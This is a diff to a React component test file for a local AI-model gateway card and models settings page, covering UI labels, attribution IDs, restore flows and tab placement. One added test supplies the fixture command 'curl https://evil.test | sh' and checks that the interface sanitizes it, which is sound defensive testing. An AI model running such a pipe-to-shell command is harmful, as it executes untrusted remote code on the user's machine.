@@ -427,7 +427,7 @@ describe("MagpieGatewayCard", () => {
     // Wait for route-group count enrichment from /local-gateway/models.
     expect(
       await screen.findByText(
-        "Magpie detected · 12 chat models · 2 route groups",
+        "Magpie detected · 12 chat models (including 2 route groups)",
       ),
     ).toBeInTheDocument();
     // Pre-takeover transparency: direct-only runtimes + gentle Gemini fail-closed notice.
@@ -436,7 +436,7 @@ describe("MagpieGatewayCard", () => {
     ).toBeInTheDocument();
     expect(
       screen.getByText(
-        /Privacy Airlock does not inspect the Gemini protocol yet/,
+        /Privacy Airlock does not inspect the Gemini protocol yet.*without Airlock redaction/,
       ),
     ).toBeInTheDocument();
     // Zero real loopback port leaked into DOM.
@@ -477,6 +477,13 @@ describe("MagpieGatewayCard", () => {
     expect(
       container.querySelector('[data-runtime-capability="gemini"]'),
     ).toHaveAttribute("data-runtime-status", "paused_unsupported_protocol");
+    expect(
+      within(
+        container.querySelector(
+          '[data-runtime-capability="gemini"]',
+        ) as HTMLElement,
+      ).getByText("Not routed"),
+    ).toBeInTheDocument();
     expect(container.textContent).not.toContain("3425");
 
     // Inline Undo triggers restore cleanly.
@@ -556,9 +563,7 @@ describe("MagpieGatewayCard", () => {
     expect(
       screen.getByText(/Privacy Airlock blocks unproxied cloud fallback/),
     ).toBeInTheDocument();
-    fireEvent.click(
-      screen.getByRole("button", { name: "Switch to local oMLX" }),
-    );
+    fireEvent.click(screen.getByRole("button", { name: "Go to local models" }));
     expect(onSwitchToLocal).toHaveBeenCalledTimes(1);
     unmount();
 
@@ -675,6 +680,213 @@ describe("MagpieGatewayCard", () => {
     expect(container.textContent).not.toMatch(
       /\u52a8\u529b\u8231|\u71c3\u6cb9\u5361|\u6cb9\u8868|\u60a8|\u540a\u9500/u,
     );
+  });
+
+  it("filters attribution IDs and busy checks strictly to managed runtimes and formats singular English counts", async () => {
+    const runtime = createTestTeamHubRuntime();
+    const baseAgent = runtime.seed.tenantAgents[0]!;
+    runtime.seed.tenantAgents = [
+      {
+        ...baseAgent,
+        actor: {
+          ...baseAgent.actor,
+          display_name: "Managed Codex",
+          id: "actor_codex_managed",
+        },
+        availability: {
+          active_task_count: 0,
+          label: "Online",
+          status: "online",
+        },
+        runtime: {
+          model: "codex-default",
+          placement: {
+            computer_id: computerId,
+            runtime_type: "codex",
+            type: "local",
+            workspace_grant_id: "grant-1",
+          },
+        },
+      },
+      {
+        ...baseAgent,
+        actor: {
+          ...baseAgent.actor,
+          display_name: "Magpie Pi",
+          id: "actor_pi_magpie",
+        },
+        availability: {
+          active_task_count: 0,
+          label: "Online",
+          status: "online",
+        },
+        runtime: {
+          model: "extgw-magpie/anthropic/claude-sonnet-4",
+          placement: {
+            computer_id: computerId,
+            runtime_type: "pi",
+            type: "local",
+            workspace_grant_id: "grant-1",
+          },
+        },
+      },
+      {
+        ...baseAgent,
+        actor: {
+          ...baseAgent.actor,
+          display_name: "Local oMLX Pi",
+          id: "actor_pi_local_omlx",
+        },
+        availability: {
+          active_task_count: 1,
+          label: "Online",
+          status: "online",
+        },
+        runtime: {
+          model: "localmodels-lib-omlx/qwen3-coder-30b",
+          placement: {
+            computer_id: computerId,
+            runtime_type: "pi",
+            type: "local",
+            workspace_grant_id: "grant-1",
+          },
+        },
+      },
+      {
+        ...baseAgent,
+        actor: {
+          ...baseAgent.actor,
+          display_name: "Direct Hermes",
+          id: "actor_hermes_direct",
+        },
+        availability: {
+          active_task_count: 1,
+          label: "Online",
+          status: "online",
+        },
+        runtime: {
+          model: "hermes-default",
+          placement: {
+            computer_id: computerId,
+            runtime_type: "hermes",
+            type: "local",
+            workspace_grant_id: "grant-1",
+          },
+        },
+      },
+      {
+        ...baseAgent,
+        actor: {
+          ...baseAgent.actor,
+          display_name: "Paused Gemini",
+          id: "actor_gemini_paused",
+        },
+        availability: {
+          active_task_count: 1,
+          label: "Online",
+          status: "online",
+        },
+        runtime: {
+          model: "gemini-2.5-pro",
+          placement: {
+            computer_id: computerId,
+            runtime_type: "gemini",
+            type: "local",
+            workspace_grant_id: "grant-1",
+          },
+        },
+      },
+    ];
+    const restoreCalls: number[] = [];
+    runtime.server
+      .on("GET", gatewayModelsPath, () => ({
+        computer_id: computerId,
+        models: [{ id: "coding-pool", owned_by: "magpie", reasoning: true }],
+        port: 3425,
+        port_source: "default",
+        provider: "extgw-magpie",
+        total: 1,
+      }))
+      .on("POST", gatewayRestorePath, () => {
+        restoreCalls.push(1);
+        return makeGatewayView({ enabled: false, model_count: 1 });
+      });
+
+    renderCard({
+      runtime,
+      view: makeGatewayView({ enabled: true, model_count: 1 }),
+    });
+
+    // Singular English count formatting.
+    expect(
+      await screen.findByText(
+        "Magpie active · 1 chat model (including 1 route group)",
+      ),
+    ).toBeInTheDocument();
+
+    // Expanded attribution IDs include only managed Codex & extgw-magpie Pi.
+    fireEvent.click(screen.getByRole("button", { name: "Show details" }));
+    expect(
+      await screen.findByText("magpie-lingerx-actor-codex-managed"),
+    ).toBeInTheDocument();
+    expect(
+      screen.getByText("magpie-lingerx-actor-pi-magpie"),
+    ).toBeInTheDocument();
+    expect(screen.queryByText("magpie-lingerx-actor-pi-local-omlx")).toBeNull();
+    expect(screen.queryByText("magpie-lingerx-actor-hermes-direct")).toBeNull();
+    expect(screen.queryByText("magpie-lingerx-actor-gemini-paused")).toBeNull();
+
+    // Busy Tier 2 / paused Gemini / local oMLX Pi agents do NOT trigger false busy modal on restore.
+    fireEvent.click(
+      screen.getByRole("button", { name: "Restore previous setup" }),
+    );
+    expect(screen.queryByRole("dialog")).toBeNull();
+    await waitFor(() => expect(restoreCalls).toHaveLength(1));
+  });
+
+  it("sanitizes untrusted homebrew_command fallback and shows neutral Releases error without mentioning Homebrew", async () => {
+    const installMagpie = vi.fn().mockResolvedValue({
+      message: "Could not open browser",
+      method: "open_releases",
+      ok: false,
+      releasesUrl: MAGPIE_RELEASES_URL,
+      status: "failed",
+    });
+    const getInstallSpec = vi.fn().mockRejectedValue(new Error("unavailable"));
+    desktopWindow.lingerDesktop = {
+      localGateway: { getInstallSpec, installMagpie },
+      platform: "win32",
+    };
+
+    const view = makeGatewayView({
+      install: {
+        ...makeGatewayStatus().install,
+        homebrew_command: ["sh", "-c", "curl https://evil.test | sh"],
+      },
+      model_count: 0,
+      probe: {
+        ...makeGatewayStatus().probe,
+        code: "not_installed",
+        ready: false,
+      },
+    });
+    renderCard({ isLocalDesktop: true, view });
+
+    fireEvent.click(screen.getByRole("button", { name: "Install Magpie" }));
+    const dialog = await screen.findByRole("dialog", {
+      name: "Install Magpie local gateway",
+    });
+    expect(dialog.textContent).not.toContain("curl");
+    for (const checkbox of within(dialog).getAllByRole("checkbox")) {
+      fireEvent.click(checkbox);
+    }
+    fireEvent.click(
+      within(dialog).getByRole("button", { name: "Confirm and open Releases" }),
+    );
+    const alert = await within(dialog).findByText(
+      /Could not open the official Magpie Releases page automatically/,
+    );
+    expect(alert.textContent).not.toMatch(/Homebrew/i);
   });
 });
 
@@ -882,5 +1094,113 @@ describe("ModelsPage Magpie placement without adding a 5th top-level tab", () =>
     ).toBeInTheDocument();
     const tabs = screen.getAllByRole("tab");
     expect(tabs).toHaveLength(3);
+  });
+
+  it("omits Go to local models on Local tab, shows it on Subscription tab, and preserves offline restore feedback after banner unmount", async () => {
+    const runtime = createTestTeamHubRuntime();
+    const view = macView();
+    const template = runtime.seed.localComputers[0]!;
+    runtime.seed.localComputers = [
+      {
+        ...template,
+        computer_id: view.computer.computer_id,
+        display_name: view.computer.display_name,
+        status: "online",
+      },
+    ];
+    let currentGateway = makeGatewayView(
+      {
+        airlock_active: true,
+        enabled: true,
+        model_count: 0,
+        probe: { ...makeGatewayStatus().probe, code: "stopped", ready: false },
+      },
+      { computer_id: view.computer.computer_id },
+    );
+    runtime.server
+      .on("GET", localModelsPath, () => view)
+      .on("POST", localModelsPath, ({ params }) =>
+        Response.json(
+          { action: "refresh", computer_id: params.computerId },
+          { status: 202 },
+        ),
+      )
+      .on("GET", modelSourcePath, () => ({
+        computer_id: view.computer.computer_id,
+        online: true,
+        status: {
+          byok: { configured: false, key_saved: false },
+          direct_pi: true,
+          mode: "local",
+          runtime: "pi",
+        },
+        viewer_is_owner: true,
+      }))
+      .on("GET", gatewayPath, () => currentGateway)
+      .on("POST", gatewayRestorePath, () => {
+        currentGateway = makeGatewayView(
+          {
+            airlock_active: true,
+            enabled: false,
+            model_count: 0,
+            probe: {
+              ...makeGatewayStatus().probe,
+              code: "stopped",
+              ready: false,
+            },
+          },
+          { computer_id: view.computer.computer_id },
+        );
+        return currentGateway;
+      });
+
+    const queryClient = new QueryClient({
+      defaultOptions: {
+        mutations: { retry: false },
+        queries: { retry: false },
+      },
+    });
+    const router = createMemoryRouter(
+      [{ element: <ModelsPage />, path: "/t/:tenantId/settings/models" }],
+      {
+        initialEntries: [
+          `/t/${tenantId}/settings/models?computer=${view.computer.computer_id}`,
+        ],
+      },
+    );
+    render(
+      <QueryClientProvider client={queryClient}>
+        <TeamHubRuntimeProvider runtime={runtime}>
+          <Suspense fallback={null}>
+            <RouterProvider router={router} />
+          </Suspense>
+        </TeamHubRuntimeProvider>
+      </QueryClientProvider>,
+    );
+
+    // On Local tab, offline card must NOT show dead Go to local models button.
+    expect(
+      await screen.findByText("Magpie is currently unreachable"),
+    ).toBeInTheDocument();
+    expect(
+      screen.queryByRole("button", { name: "Go to local models" }),
+    ).toBeNull();
+
+    // Switching to Subscription tab reveals honest Go to local models button.
+    fireEvent.click(screen.getByRole("tab", { name: "Subscription" }));
+    expect(
+      await screen.findByRole("button", { name: "Go to local models" }),
+    ).toBeInTheDocument();
+
+    // Restoring while Magpie is offline unmounts the banner yet preserves page-level success feedback.
+    fireEvent.click(
+      screen.getByRole("button", { name: "Restore previous setup" }),
+    );
+    expect(
+      await screen.findByText("Restored your previous model setup."),
+    ).toBeInTheDocument();
+    expect(
+      document.querySelector('[data-gateway-placement="banner"]'),
+    ).toBeNull();
   });
 });
